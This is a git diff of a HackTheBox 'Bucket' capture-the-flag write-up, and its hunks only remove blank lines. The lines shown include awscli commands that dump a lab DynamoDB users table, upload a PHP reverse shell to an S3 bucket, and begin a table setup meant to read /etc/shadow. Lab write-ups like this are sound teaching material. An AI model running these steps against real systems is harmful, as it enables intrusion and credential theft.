@@ -17,7 +17,6 @@ This is my writeup for the Bucket machine from HackTheBox.eu and it contains my 
 ### Recon
 We begin this by running a port scan with nmap.
 ```bash
-
 nmap -p- -T4 -A -v 10.10.10.194
 # This is also the command used by using "Intense scan, all TCP ports" in zenmap
 ```
@@ -57,7 +56,6 @@ The best way to explore both of these services (S3 and DynamoDB) is to use *awsc
 First, let's take a look at DynamoDB (since that was the last one that we discovered).  
 We can get a list of tables by running list-tables. The full command would be 
 ```bash
-
 aws dynamodb list-tables --endpoint-url http://s3.bucket.htb
 ```
 
@@ -67,7 +65,6 @@ You can just put some dummy data in there since we're not accessing Amazon's ser
 
 We see that there is a single table named 'users' in the database. We'll use the 'scan' command in order to dump its contents.
 ```bash
-
 aws dynamodb scan --table-name=users --endpoint-url http://s3.bucket.htb
 ```
 
@@ -78,7 +75,6 @@ I tried using all their combinations for authentication using ssh but with no su
 
 Next, we'll try to see what we can find by exploring the S3 service.  
 ```bash
-
 aws  s3 ls --endpoint-url http://s3.bucket.htb
 ```
 First, we enumerate the buckets that are available.  
@@ -93,7 +89,6 @@ Foobar doesn't seem to have anything interesting but adserver looks like it migh
 We should check out the contents of the 'adserver' bucket now.
 
 ```bash
-
 aws --endpoint-url http://s3.bucket.htb s3 ls adserver
 aws --endpoint-url http://s3.bucket.htb s3 ls adserver/images
 ```
@@ -112,7 +107,6 @@ I used the php reverse shell from [SecLists](https://github.com/danielmiessler/S
 I renamed it myshell.php and copied it to the server
 
 ```bash
-
 aws --endpoint-url http://s3.bucket.htb s3 cp myshell.php s3://adserver/myshell.php
 ```
 
@@ -166,7 +160,6 @@ The main file that has useful information here is index.php. I downloaded that u
 This is the content of index.php. I removed the part that rendered the html page that is displayed. The interesting part is the php code found at the beginning.  
 
 ```php
-
 <?php
 require 'vendor/autoload.php';
 use Aws\DynamoDb\DynamoDbClient;
@@ -203,7 +196,6 @@ else
 # Render HTML body here (removed)
 
 <?php } ?>
-
 ```
 
 Let's state simple and obvious stuff first.  
@@ -229,7 +221,6 @@ However, after reading [this](https://stackoverflow.com/questions/8988855/includ
 Because this application ran as root I decided to try and obtain /etc/shadow.  
 
 ```bash
-
 aws dynamodb --endpoint-url http://s3.bucket.htb create-table \
     --table-name alerts \
     --attribute-definitions AttributeName=title,AttributeType=S AttributeName=data,AttributeType=S \
